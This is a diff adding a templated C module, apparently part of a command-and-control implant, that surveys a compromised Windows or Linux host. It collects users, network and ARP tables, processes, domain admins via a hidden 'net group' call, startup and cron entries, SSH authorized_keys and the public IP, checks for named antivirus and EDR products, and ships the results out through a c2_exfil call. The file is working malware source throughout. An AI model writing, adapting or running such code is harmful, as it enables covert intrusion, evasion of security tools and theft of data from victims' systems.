@@ -1,0 +1,844 @@
+#include "mod_recon.h"
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+#include <tlhelp32.h>
+#include <iphlpapi.h>
+#pragma comment(lib, "iphlpapi.lib")
+#else
+#include <unistd.h>
+#include <sys/utsname.h>
+#include <sys/sysinfo.h>
+#include <sys/socket.h>
+#include <netdb.h>
+#include <ifaddrs.h>
+#include <net/if.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <dirent.h>
+#include <pwd.h>
+#include <sys/stat.h>
+#endif
+
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+#include <stdarg.h>
+#include "c2_exfil.h"
+
+#define RECON_BUF_SZ 131072
+
+static char recon_buf[RECON_BUF_SZ];
+static int  recon_pos  = 0;
+static int  recon_done = 0;
+static int  recon_force = 0;
+
+static void recon_append(const char *fmt, ...) {
+    va_list args;
+    va_start(args, fmt);
+    int remaining = RECON_BUF_SZ - recon_pos;
+    if (remaining > 0) {
+        int w = vsnprintf(recon_buf + recon_pos, remaining, fmt, args);
+        if (w > 0) recon_pos += w;
+    }
+    va_end(args);
+}
+
+int mod_recon_init(void) {
+    recon_pos = 0;
+    return 0;
+}
+
+void mod_recon_cleanup(void) {
+    recon_pos = 0;
+}
+
+#ifdef _WIN32
+
+{% if "system_info" in mod.checks or mod.checks is not defined %}
+static void recon_sysinfo(void) {
+    char computer[MAX_COMPUTERNAME_LENGTH + 1];
+    DWORD sz = sizeof(computer);
+    GetComputerNameA(computer, &sz);
+
+    char user[256];
+    sz = sizeof(user);
+    GetUserNameA(user, &sz);
+
+    OSVERSIONINFOEXA osvi = { .dwOSVersionInfoSize = sizeof(osvi) };
+    GetVersionExA((OSVERSIONINFOA *)&osvi);
+
+    SYSTEM_INFO si;
+    GetSystemInfo(&si);
+
+    MEMORYSTATUSEX mem = { .dwLength = sizeof(mem) };
+    GlobalMemoryStatusEx(&mem);
+
+    recon_append("=== SYSTEM INFO ===\n");
+    recon_append("Computer: %s\n", computer);
+    recon_append("User: %s\n", user);
+    recon_append("OS: %lu.%lu.%lu\n", osvi.dwMajorVersion, osvi.dwMinorVersion, osvi.dwBuildNumber);
+    recon_append("Arch: %s\n", si.wProcessorArchitecture == 9 ? "x64" : "x86");
+    recon_append("Processors: %lu\n", si.dwNumberOfProcessors);
+    recon_append("RAM: %llu MB\n", mem.ullTotalPhys / (1024 * 1024));
+
+    /* Use registry instead of NetGetJoinInformation to avoid RPC/DCOM startup */
+    {
+        char domain_buf[256] = {0};
+        DWORD domain_sz = sizeof(domain_buf);
+        HKEY hk;
+        if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+            "SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters",
+            0, KEY_READ, &hk) == ERROR_SUCCESS) {
+            DWORD type;
+            if (RegQueryValueExA(hk, "Domain", NULL, &type, (LPBYTE)domain_buf, &domain_sz) == ERROR_SUCCESS
+                && domain_buf[0]) {
+                recon_append("Domain: %s\n", domain_buf);
+            } else {
+                domain_sz = sizeof(domain_buf);
+                if (RegQueryValueExA(hk, "NV Domain", NULL, &type, (LPBYTE)domain_buf, &domain_sz) == ERROR_SUCCESS
+                    && domain_buf[0]) {
+                    recon_append("Domain: %s\n", domain_buf);
+                }
+            }
+            RegCloseKey(hk);
+        }
+        if (!domain_buf[0]) {
+            char workgroup[256] = {0}; DWORD wg_sz = sizeof(workgroup);
+            if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+                "SYSTEM\\CurrentControlSet\\Services\\lanmanworkstation\\Parameters",
+                0, KEY_READ, &hk) == ERROR_SUCCESS) {
+                DWORD type;
+                RegQueryValueExA(hk, "Workgroup", NULL, &type, (LPBYTE)workgroup, &wg_sz);
+                if (workgroup[0]) recon_append("Workgroup: %s\n", workgroup);
+                RegCloseKey(hk);
+            }
+        }
+    }
+}
+{% endif %}
+
+{% if "network" in mod.checks or mod.checks is not defined %}
+static void recon_network(void) {
+    recon_append("\n=== NETWORK ===\n");
+
+    ULONG buf_sz = 0;
+    GetAdaptersInfo(NULL, &buf_sz);
+    IP_ADAPTER_INFO *adapters = (IP_ADAPTER_INFO *)malloc(buf_sz);
+    if (adapters && GetAdaptersInfo(adapters, &buf_sz) == NO_ERROR) {
+        IP_ADAPTER_INFO *a = adapters;
+        while (a) {
+            recon_append("Adapter: %s\n", a->Description);
+            recon_append("  IP: %s\n", a->IpAddressList.IpAddress.String);
+            recon_append("  Gateway: %s\n", a->GatewayList.IpAddress.String);
+            recon_append("  MAC: %02X:%02X:%02X:%02X:%02X:%02X\n",
+                a->Address[0], a->Address[1], a->Address[2],
+                a->Address[3], a->Address[4], a->Address[5]);
+            a = a->Next;
+        }
+    }
+    free(adapters);
+
+    ULONG arp_sz = 0;
+    GetIpNetTable(NULL, &arp_sz, FALSE);
+    MIB_IPNETTABLE *arp = (MIB_IPNETTABLE *)malloc(arp_sz);
+    if (arp && GetIpNetTable(arp, &arp_sz, FALSE) == NO_ERROR) {
+        recon_append("ARP entries: %lu\n", arp->dwNumEntries);
+        for (DWORD i = 0; i < arp->dwNumEntries && i < 50; i++) {
+            struct in_addr addr;
+            addr.S_un.S_addr = arp->table[i].dwAddr;
+            recon_append("  %s -> %02X:%02X:%02X:%02X:%02X:%02X\n",
+                inet_ntoa(addr),
+                arp->table[i].bPhysAddr[0], arp->table[i].bPhysAddr[1],
+                arp->table[i].bPhysAddr[2], arp->table[i].bPhysAddr[3],
+                arp->table[i].bPhysAddr[4], arp->table[i].bPhysAddr[5]);
+        }
+    }
+    free(arp);
+
+    ULONG tcp_sz = 0;
+    GetTcpTable(NULL, &tcp_sz, FALSE);
+    MIB_TCPTABLE *tcp = (MIB_TCPTABLE *)malloc(tcp_sz);
+    if (tcp && GetTcpTable(tcp, &tcp_sz, FALSE) == NO_ERROR) {
+        recon_append("Active TCP: %lu\n", tcp->dwNumEntries);
+    }
+    free(tcp);
+}
+{% endif %}
+
+{% if "processes" in mod.checks or mod.checks is not defined %}
+static void recon_processes(void) {
+    recon_append("\n=== PROCESSES ===\n");
+
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return;
+
+    PROCESSENTRY32 pe = { .dwSize = sizeof(pe) };
+    if (Process32First(snap, &pe)) {
+        do {
+            recon_append("PID=%lu  PPID=%lu  %s\n",
+                pe.th32ProcessID, pe.th32ParentProcessID, pe.szExeFile);
+        } while (Process32Next(snap, &pe));
+    }
+    CloseHandle(snap);
+}
+{% endif %}
+
+{% if "security_products" in mod.checks or mod.checks is not defined %}
+static void recon_security(void) {
+    recon_append("\n=== SECURITY ===\n");
+
+    static const char *av_procs[] = {
+        "MsMpEng.exe", "MsSense.exe",           
+        "cb.exe", "CbDefense.exe",              
+        "CSFalconService.exe",                   
+        "SentinelAgent.exe",                     
+        "coreServiceShell.exe",                  
+        "avp.exe",                               
+        "bdagent.exe",                           
+        "savservice.exe",                        
+        "CylanceSvc.exe",                        
+        "xagt.exe",                              
+        "elastic-agent.exe",                     
+        "osqueryd.exe",                          
+        "sysmon.exe", "Sysmon64.exe",           
+        NULL
+    };
+
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return;
+
+    PROCESSENTRY32 pe = { .dwSize = sizeof(pe) };
+    if (Process32First(snap, &pe)) {
+        do {
+            for (int i = 0; av_procs[i]; i++) {
+                if (_stricmp(pe.szExeFile, av_procs[i]) == 0) {
+                    recon_append("  [!] %s (PID %lu)\n", pe.szExeFile, pe.th32ProcessID);
+                }
+            }
+        } while (Process32Next(snap, &pe));
+    }
+    CloseHandle(snap);
+
+    HKEY hkey;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+            "SYSTEM\\CurrentControlSet\\Services\\SharedAccess\\Parameters\\FirewallPolicy\\StandardProfile",
+            0, KEY_READ, &hkey) == ERROR_SUCCESS) {
+        DWORD enabled = 0, sz = sizeof(enabled);
+        RegQueryValueExA(hkey, "EnableFirewall", NULL, NULL, (BYTE *)&enabled, &sz);
+        recon_append("Firewall: %s\n", enabled ? "ENABLED" : "DISABLED");
+        RegCloseKey(hkey);
+    }
+}
+{% endif %}
+
+{% if "installed_software" in mod.checks %}
+static void recon_software(void) {
+    recon_append("\n=== INSTALLED SOFTWARE ===\n");
+
+    HKEY hkey;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+            "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall",
+            0, KEY_READ | KEY_ENUMERATE_SUB_KEYS, &hkey) == ERROR_SUCCESS) {
+
+        char subkey[256];
+        DWORD idx = 0, sz;
+        while ((sz = sizeof(subkey)), RegEnumKeyExA(hkey, idx++, subkey, &sz, NULL, NULL, NULL, NULL) == ERROR_SUCCESS) {
+            HKEY sub;
+            if (RegOpenKeyExA(hkey, subkey, 0, KEY_READ, &sub) == ERROR_SUCCESS) {
+                char name[256] = {0};
+                DWORD name_sz = sizeof(name);
+                RegQueryValueExA(sub, "DisplayName", NULL, NULL, (BYTE *)name, &name_sz);
+                if (name[0]) {
+                    recon_append("  %s\n", name);
+                }
+                RegCloseKey(sub);
+            }
+        }
+        RegCloseKey(hkey);
+    }
+}
+{% endif %}
+
+{% if "domain_recon" in mod.checks %}
+static void recon_domain(void) {
+    recon_append("\n=== DOMAIN RECON ===\n");
+
+    char logonserver[256] = {0};
+    GetEnvironmentVariableA("LOGONSERVER", logonserver, sizeof(logonserver));
+    if (logonserver[0]) {
+        recon_append("Logon Server: %s\n", logonserver);
+    }
+
+    char userdomain[256] = {0};
+    GetEnvironmentVariableA("USERDOMAIN", userdomain, sizeof(userdomain));
+    if (userdomain[0]) {
+        recon_append("User Domain: %s\n", userdomain);
+    }
+
+    char cmd[] = "net group \"Domain Admins\" /domain";
+    SECURITY_ATTRIBUTES sa = { .nLength = sizeof(sa), .bInheritHandle = TRUE };
+    HANDLE hRead, hWrite;
+    CreatePipe(&hRead, &hWrite, &sa, 0);
+
+    STARTUPINFOA si = { .cb = sizeof(si) };
+    si.dwFlags = STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW;
+    si.hStdOutput = hWrite;
+    si.hStdError = hWrite;
+    si.wShowWindow = SW_HIDE;
+
+    PROCESS_INFORMATION pi;
+    if (CreateProcessA(NULL, cmd, NULL, NULL, TRUE,
+                       CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+        CloseHandle(hWrite);
+        char output[4096] = {0};
+        DWORD bytesRead;
+        ReadFile(hRead, output, sizeof(output) - 1, &bytesRead, NULL);
+        WaitForSingleObject(pi.hProcess, 10000);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        recon_append("Domain Admins:\n%s\n", output);
+    } else {
+        CloseHandle(hWrite);
+    }
+    CloseHandle(hRead);
+}
+{% endif %}
+
+static void recon_env_vars(void) {
+    recon_append("\n=== ENVIRONMENT VARIABLES ===\n");
+    static const char *interesting_vars[] = {
+        "PATH", "TEMP", "TMP", "APPDATA", "LOCALAPPDATA",
+        "PROGRAMFILES", "PROGRAMFILES(X86)", "PROGRAMDATA",
+        "USERPROFILE", "HOMEDRIVE", "HOMEPATH", "SYSTEMROOT",
+        "COMPUTERNAME", "USERNAME", "USERDOMAIN", "LOGONSERVER",
+        "PROCESSOR_ARCHITECTURE", "NUMBER_OF_PROCESSORS",
+        "OS", "PATHEXT", "COMSPEC", "PSModulePath",
+        NULL
+    };
+    for (int i = 0; interesting_vars[i]; i++) {
+        char val[512] = {0};
+        if (GetEnvironmentVariableA(interesting_vars[i], val, sizeof(val)) > 0) {
+            recon_append("%s=%s\n", interesting_vars[i], val);
+        }
+    }
+}
+
+static void recon_startup_items(void) {
+    recon_append("\n=== STARTUP PROGRAMS ===\n");
+    static const char *startup_keys[] = {
+        "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+        "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce",
+        NULL
+    };
+    HKEY roots[] = { HKEY_CURRENT_USER, HKEY_LOCAL_MACHINE };
+    const char *root_names[] = { "HKCU", "HKLM" };
+    for (int r = 0; r < 2; r++) {
+        for (int k = 0; startup_keys[k]; k++) {
+            HKEY hkey;
+            if (RegOpenKeyExA(roots[r], startup_keys[k], 0, KEY_READ, &hkey) == ERROR_SUCCESS) {
+                char name[256]; DWORD name_sz;
+                char data[512]; DWORD data_sz, type;
+                DWORD idx = 0;
+                while (1) {
+                    name_sz = sizeof(name);
+                    data_sz = sizeof(data);
+                    if (RegEnumValueA(hkey, idx++, name, &name_sz, NULL, &type,
+                                      (BYTE *)data, &data_sz) != ERROR_SUCCESS) break;
+                    if (type == REG_SZ || type == REG_EXPAND_SZ) {
+                        recon_append("  [%s] %s = %s\n", root_names[r], name, data);
+                    }
+                }
+                RegCloseKey(hkey);
+            }
+        }
+    }
+}
+
+static void recon_scheduled_tasks(void) {
+    recon_append("\n=== SCHEDULED TASKS ===\n");
+    char cmd[] = "schtasks /query /fo CSV /nh";
+    SECURITY_ATTRIBUTES sa = { .nLength = sizeof(sa), .bInheritHandle = TRUE };
+    HANDLE hRead, hWrite;
+    CreatePipe(&hRead, &hWrite, &sa, 0);
+
+    STARTUPINFOA si = { .cb = sizeof(si) };
+    si.dwFlags = STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW;
+    si.hStdOutput = hWrite;
+    si.hStdError = hWrite;
+    si.wShowWindow = SW_HIDE;
+
+    PROCESS_INFORMATION pi;
+    if (CreateProcessA(NULL, cmd, NULL, NULL, TRUE,
+                       CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+        CloseHandle(hWrite);
+        char output[8192] = {0};
+        DWORD bytesRead;
+        ReadFile(hRead, output, sizeof(output) - 1, &bytesRead, NULL);
+        WaitForSingleObject(pi.hProcess, 10000);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+
+        int show = (int)bytesRead;
+        if (show > 4000) show = 4000;
+        output[show] = '\0';
+        recon_append("%s\n", output);
+    } else {
+        CloseHandle(hWrite);
+        recon_append("  (failed to query)\n");
+    }
+    CloseHandle(hRead);
+}
+
+static void recon_recent_files(void) {
+    recon_append("\n=== RECENT FILES ===\n");
+    char recent[MAX_PATH] = {0};
+    if (GetEnvironmentVariableA("APPDATA", recent, MAX_PATH)) {
+        char path[MAX_PATH];
+        snprintf(path, MAX_PATH, "%s\\Microsoft\\Windows\\Recent\\*", recent);
+        WIN32_FIND_DATAA fd;
+        HANDLE hFind = FindFirstFileA(path, &fd);
+        if (hFind != INVALID_HANDLE_VALUE) {
+            int count = 0;
+            do {
+                if (fd.cFileName[0] == '.') continue;
+                if (count++ >= 30) { recon_append("  ...(more)\n"); break; }
+                SYSTEMTIME st;
+                FileTimeToSystemTime(&fd.ftLastWriteTime, &st);
+                recon_append("  %04d-%02d-%02d %02d:%02d  %s\n",
+                    st.wYear, st.wMonth, st.wDay, st.wHour, st.wMinute,
+                    fd.cFileName);
+            } while (FindNextFileA(hFind, &fd));
+            FindClose(hFind);
+        }
+    }
+}
+
+#endif
+
+#ifndef _WIN32
+
+static void read_file_to_recon(const char *path, int max_bytes) {
+    FILE *f = fopen(path, "r");
+    if (!f) return;
+    char line[512];
+    int total = 0;
+    while (fgets(line, sizeof(line), f) && total < max_bytes) {
+        recon_append("%s", line);
+        total += (int)strlen(line);
+    }
+    fclose(f);
+}
+
+static void run_cmd_to_recon(const char *cmd, int max_bytes) {
+    FILE *p = popen(cmd, "r");
+    if (!p) return;
+    char line[512];
+    int total = 0;
+    while (fgets(line, sizeof(line), p) && total < max_bytes) {
+        recon_append("%s", line);
+        total += (int)strlen(line);
+    }
+    pclose(p);
+}
+
+{% if "system_info" in mod.checks or mod.checks is not defined %}
+static void recon_sysinfo_linux(void) {
+    recon_append("=== SYSTEM INFO ===\n");
+
+    char hostname[256] = {0};
+    gethostname(hostname, sizeof(hostname) - 1);
+    recon_append("Hostname: %s\n", hostname);
+
+    const char *user = getenv("USER");
+    if (!user) user = getenv("LOGNAME");
+    if (!user) { struct passwd *pw = getpwuid(getuid()); if (pw) user = pw->pw_name; }
+    recon_append("User: %s (uid=%d gid=%d)\n", user ? user : "unknown", getuid(), getgid());
+    if (getuid() == 0) recon_append("  ** RUNNING AS ROOT **\n");
+
+    struct utsname un;
+    if (uname(&un) == 0) {
+        recon_append("Kernel: %s %s %s\n", un.sysname, un.release, un.machine);
+    }
+
+    recon_append("--- /etc/os-release ---\n");
+    read_file_to_recon("/etc/os-release", 1024);
+
+    struct sysinfo si;
+    if (sysinfo(&si) == 0) {
+        recon_append("Uptime: %ld sec\n", si.uptime);
+        recon_append("RAM: %lu MB total, %lu MB free\n",
+            (unsigned long)(si.totalram * si.mem_unit / (1024*1024)),
+            (unsigned long)(si.freeram * si.mem_unit / (1024*1024)));
+        recon_append("Procs: %d\n", si.procs);
+    }
+
+    long ncpu = sysconf(_SC_NPROCESSORS_ONLN);
+    if (ncpu > 0) recon_append("CPUs: %ld\n", ncpu);
+}
+{% endif %}
+
+{% if "network" in mod.checks or mod.checks is not defined %}
+static void recon_network_linux(void) {
+    recon_append("\n=== NETWORK ===\n");
+
+    struct ifaddrs *ifa, *p;
+    if (getifaddrs(&ifa) == 0) {
+        for (p = ifa; p; p = p->ifa_next) {
+            if (!p->ifa_addr) continue;
+            if (p->ifa_addr->sa_family == AF_INET) {
+                struct sockaddr_in *sa = (struct sockaddr_in *)p->ifa_addr;
+                recon_append("  %s: %s", p->ifa_name, inet_ntoa(sa->sin_addr));
+                if (p->ifa_netmask) {
+                    struct sockaddr_in *nm = (struct sockaddr_in *)p->ifa_netmask;
+                    recon_append("/%s", inet_ntoa(nm->sin_addr));
+                }
+                recon_append("\n");
+            }
+        }
+        freeifaddrs(ifa);
+    }
+
+    recon_append("--- ARP ---\n");
+    read_file_to_recon("/proc/net/arp", 4096);
+
+    recon_append("--- DNS ---\n");
+    read_file_to_recon("/etc/resolv.conf", 1024);
+
+    recon_append("--- Listening ports ---\n");
+    run_cmd_to_recon("ss -tlnp 2>/dev/null || netstat -tlnp 2>/dev/null", 4096);
+}
+{% endif %}
+
+{% if "processes" in mod.checks or mod.checks is not defined %}
+static void recon_processes_linux(void) {
+    recon_append("\n=== PROCESSES ===\n");
+
+    DIR *d = opendir("/proc");
+    if (!d) return;
+    struct dirent *ent;
+    while ((ent = readdir(d)) != NULL) {
+        char *endp;
+        long pid = strtol(ent->d_name, &endp, 10);
+        if (*endp != '\0' || pid <= 0) continue;
+
+        char path[128], cmdline[256] = {0}, status_user[64] = {0};
+        snprintf(path, sizeof(path), "/proc/%ld/cmdline", pid);
+        FILE *f = fopen(path, "r");
+        if (f) {
+            int n = (int)fread(cmdline, 1, sizeof(cmdline) - 1, f);
+            for (int i = 0; i < n; i++) if (cmdline[i] == '\0') cmdline[i] = ' ';
+            fclose(f);
+        }
+        if (!cmdline[0]) {
+            snprintf(path, sizeof(path), "/proc/%ld/comm", pid);
+            f = fopen(path, "r");
+            if (f) { fgets(cmdline, sizeof(cmdline), f); fclose(f); }
+            char *nl = strchr(cmdline, '\n'); if (nl) *nl = '\0';
+        }
+
+        snprintf(path, sizeof(path), "/proc/%ld/status", pid);
+        f = fopen(path, "r");
+        if (f) {
+            char line[256];
+            while (fgets(line, sizeof(line), f)) {
+                if (strncmp(line, "Uid:", 4) == 0) {
+                    int uid = 0; sscanf(line + 4, "%d", &uid);
+                    snprintf(status_user, sizeof(status_user), "uid=%d", uid);
+                    break;
+                }
+            }
+            fclose(f);
+        }
+
+        recon_append("PID=%-6ld %-10s %s\n", pid, status_user, cmdline);
+    }
+    closedir(d);
+}
+{% endif %}
+
+{% if "security_products" in mod.checks or mod.checks is not defined %}
+static void recon_security_linux(void) {
+    recon_append("\n=== SECURITY ===\n");
+
+    static const char *sec_procs[] = {
+        "auditd", "osqueryd", "ossec", "wazuh",
+        "falcon-sensor", "CbOsxSensorService", "ds_agent",
+        "clamd", "freshclam", "rkhunter", "chkrootkit",
+        "snort", "suricata", "zeek", "sysmon",
+        "elastic-agent", "filebeat", "auditbeat",
+        NULL
+    };
+
+    DIR *d = opendir("/proc");
+    if (!d) return;
+    struct dirent *ent;
+    while ((ent = readdir(d)) != NULL) {
+        char *endp;
+        long pid = strtol(ent->d_name, &endp, 10);
+        if (*endp != '\0' || pid <= 0) continue;
+
+        char path[128], comm[64] = {0};
+        snprintf(path, sizeof(path), "/proc/%ld/comm", pid);
+        FILE *f = fopen(path, "r");
+        if (!f) continue;
+        fgets(comm, sizeof(comm), f);
+        fclose(f);
+        char *nl = strchr(comm, '\n'); if (nl) *nl = '\0';
+
+        for (int i = 0; sec_procs[i]; i++) {
+            if (strcasecmp(comm, sec_procs[i]) == 0)
+                recon_append("  [!] %s (PID %ld)\n", comm, pid);
+        }
+    }
+    closedir(d);
+
+    if (access("/etc/selinux/config", F_OK) == 0) {
+        recon_append("SELinux: present\n");
+        run_cmd_to_recon("getenforce 2>/dev/null", 64);
+    }
+    run_cmd_to_recon("iptables -L -n --line-numbers 2>/dev/null | head -30", 2048);
+    if (access("/usr/sbin/ufw", X_OK) == 0)
+        run_cmd_to_recon("ufw status 2>/dev/null", 512);
+}
+{% endif %}
+
+{% if "installed_software" in mod.checks %}
+static void recon_software_linux(void) {
+    recon_append("\n=== INSTALLED SOFTWARE ===\n");
+    if (access("/usr/bin/dpkg", X_OK) == 0)
+        run_cmd_to_recon("dpkg -l 2>/dev/null | tail -n +6 | awk '{print $2, $3}' | head -100", 8192);
+    else if (access("/usr/bin/rpm", X_OK) == 0)
+        run_cmd_to_recon("rpm -qa --qf '%{NAME} %{VERSION}\\n' 2>/dev/null | head -100", 8192);
+    else if (access("/usr/bin/pacman", X_OK) == 0)
+        run_cmd_to_recon("pacman -Q 2>/dev/null | head -100", 8192);
+}
+{% endif %}
+
+{% if "domain_recon" in mod.checks %}
+static void recon_domain_linux(void) {
+    recon_append("\n=== DOMAIN RECON ===\n");
+    if (access("/usr/sbin/realm", X_OK) == 0)
+        run_cmd_to_recon("realm list 2>/dev/null", 2048);
+    if (access("/usr/bin/klist", X_OK) == 0)
+        run_cmd_to_recon("klist 2>/dev/null", 2048);
+    recon_append("--- SSSD ---\n");
+    read_file_to_recon("/etc/sssd/sssd.conf", 2048);
+}
+{% endif %}
+
+static void recon_env_vars_linux(void) {
+    recon_append("\n=== ENVIRONMENT VARIABLES ===\n");
+    static const char *vars[] = {
+        "PATH", "HOME", "USER", "SHELL", "LANG", "TERM",
+        "DISPLAY", "WAYLAND_DISPLAY", "XDG_SESSION_TYPE",
+        "SSH_AUTH_SOCK", "SSH_CONNECTION", "SUDO_USER",
+        "HOSTNAME", "LOGNAME", "PWD", "TMPDIR",
+        NULL
+    };
+    for (int i = 0; vars[i]; i++) {
+        const char *v = getenv(vars[i]);
+        if (v) recon_append("%s=%s\n", vars[i], v);
+    }
+}
+
+static void recon_persistence_linux(void) {
+    recon_append("\n=== CRONTAB ===\n");
+    run_cmd_to_recon("crontab -l 2>/dev/null", 4096);
+
+    recon_append("\n=== SYSTEMD USER SERVICES ===\n");
+    run_cmd_to_recon("systemctl --user list-unit-files --type=service --state=enabled 2>/dev/null", 4096);
+
+    recon_append("\n=== /etc/cron.d ===\n");
+    run_cmd_to_recon("ls -la /etc/cron.d/ 2>/dev/null", 2048);
+}
+
+static void recon_ssh_keys_linux(void) {
+    recon_append("\n=== SSH ===\n");
+    const char *home = getenv("HOME");
+    if (!home) return;
+    char path[512];
+
+    snprintf(path, sizeof(path), "%s/.ssh/authorized_keys", home);
+    if (access(path, F_OK) == 0) {
+        recon_append("authorized_keys:\n");
+        read_file_to_recon(path, 4096);
+    }
+
+    snprintf(path, sizeof(path), "%s/.ssh/known_hosts", home);
+    if (access(path, F_OK) == 0) {
+        recon_append("known_hosts entries:\n");
+        run_cmd_to_recon("wc -l < ~/.ssh/known_hosts 2>/dev/null", 64);
+    }
+
+    snprintf(path, sizeof(path), "%s/.ssh", home);
+    recon_append("SSH dir listing:\n");
+    char cmd[600];
+    snprintf(cmd, sizeof(cmd), "ls -la '%s/' 2>/dev/null", path);
+    run_cmd_to_recon(cmd, 2048);
+}
+
+static void recon_containers_linux(void) {
+    recon_append("\n=== CONTAINERS ===\n");
+    if (access("/.dockerenv", F_OK) == 0)
+        recon_append("  ** INSIDE DOCKER CONTAINER **\n");
+
+    FILE *f = fopen("/proc/1/cgroup", "r");
+    if (f) {
+        char line[256];
+        while (fgets(line, sizeof(line), f)) {
+            if (strstr(line, "docker") || strstr(line, "lxc") || strstr(line, "kubepods"))
+                recon_append("  cgroup: %s", line);
+        }
+        fclose(f);
+    }
+
+    if (access("/usr/bin/docker", X_OK) == 0)
+        run_cmd_to_recon("docker ps --format 'table {{ '{{' }}.ID{{ '}}' }}\t{{ '{{' }}.Image{{ '}}' }}\t{{ '{{' }}.Status{{ '}}' }}' 2>/dev/null", 4096);
+}
+
+#endif
+
+static void recon_public_ip(void) {
+    recon_append("\n=== PUBLIC IP ===\n");
+
+    struct addrinfo hints = {0}, *res = NULL;
+    hints.ai_family = AF_INET;
+    hints.ai_socktype = SOCK_STREAM;
+    if (getaddrinfo("api.ipify.org", "80", &hints, &res) != 0 || !res) {
+        recon_append("  (lookup failed)\n");
+        return;
+    }
+
+#ifdef _WIN32
+    SOCKET s = socket(res->ai_family, res->ai_socktype, res->ai_protocol);
+    if (s == INVALID_SOCKET) { freeaddrinfo(res); recon_append("  (socket failed)\n"); return; }
+#else
+    int s = socket(res->ai_family, res->ai_socktype, res->ai_protocol);
+    if (s < 0) { freeaddrinfo(res); recon_append("  (socket failed)\n"); return; }
+#endif
+
+    if (connect(s, res->ai_addr, (int)res->ai_addrlen) != 0) {
+        freeaddrinfo(res);
+#ifdef _WIN32
+        closesocket(s);
+#else
+        close(s);
+#endif
+        recon_append("  (connect failed)\n");
+        return;
+    }
+    freeaddrinfo(res);
+
+    const char *req = "GET / HTTP/1.0\r\nHost: api.ipify.org\r\nConnection: close\r\n\r\n";
+    send(s, req, (int)strlen(req), 0);
+
+    char buf[512] = {0};
+    int total = 0, n;
+    while (total < (int)sizeof(buf) - 1) {
+        n = recv(s, buf + total, (int)sizeof(buf) - 1 - total, 0);
+        if (n <= 0) break;
+        total += n;
+    }
+    buf[total] = '\0';
+
+#ifdef _WIN32
+    closesocket(s);
+#else
+    close(s);
+#endif
+
+    char *body = strstr(buf, "\r\n\r\n");
+    if (body) {
+        body += 4;
+        char *nl = strchr(body, '\n');
+        if (nl) *nl = '\0';
+        char *cr = strchr(body, '\r');
+        if (cr) *cr = '\0';
+        recon_append("Public IP: %s\n", body);
+    } else {
+        recon_append("  (parse failed)\n");
+    }
+}
+
+int mod_recon_tick(const char *host, int port) {
+    if (recon_done) return 0;
+
+{% if not mod.runs_in_loop %}
+    if (!recon_force) return 0;
+    recon_force = 0;
+{% endif %}
+    recon_done = 1;
+    recon_pos = 0;
+
+#ifdef _WIN32
+{% if "system_info" in mod.checks or mod.checks is not defined %}
+    recon_sysinfo();
+{% endif %}
+{% if "network" in mod.checks or mod.checks is not defined %}
+    recon_network();
+{% endif %}
+{% if "processes" in mod.checks or mod.checks is not defined %}
+    recon_processes();
+{% endif %}
+{% if "security_products" in mod.checks or mod.checks is not defined %}
+    recon_security();
+{% endif %}
+{% if "installed_software" in mod.checks %}
+    recon_software();
+{% endif %}
+{% if "domain_recon" in mod.checks %}
+    recon_domain();
+{% endif %}
+    recon_env_vars();
+    recon_startup_items();
+{% if "scheduled_tasks" in mod.checks or mod.checks is not defined %}
+    recon_scheduled_tasks();
+{% endif %}
+    recon_recent_files();
+    recon_public_ip();
+#else
+{% if "system_info" in mod.checks or mod.checks is not defined %}
+    recon_sysinfo_linux();
+{% endif %}
+{% if "network" in mod.checks or mod.checks is not defined %}
+    recon_network_linux();
+{% endif %}
+{% if "processes" in mod.checks or mod.checks is not defined %}
+    recon_processes_linux();
+{% endif %}
+{% if "security_products" in mod.checks or mod.checks is not defined %}
+    recon_security_linux();
+{% endif %}
+{% if "installed_software" in mod.checks %}
+    recon_software_linux();
+{% endif %}
+{% if "domain_recon" in mod.checks %}
+    recon_domain_linux();
+{% endif %}
+    recon_env_vars_linux();
+    recon_persistence_linux();
+    recon_ssh_keys_linux();
+    recon_containers_linux();
+    recon_public_ip();
+#endif
+
+    c2_exfil("RECON", recon_buf, recon_pos);
+    recon_done = 1;
+    return 0;
+}
+
+int mod_recon_trigger(const char *host, int port) {
+    recon_done = 0;
+    recon_force = 1;
+    return mod_recon_tick(host, port);
+}
+
+int mod_recon_drain(char *out, int out_sz) {
+    int n = recon_pos < out_sz ? recon_pos : out_sz;
+    memcpy(out, recon_buf, n);
+    recon_pos = 0;
+    return n;
+}
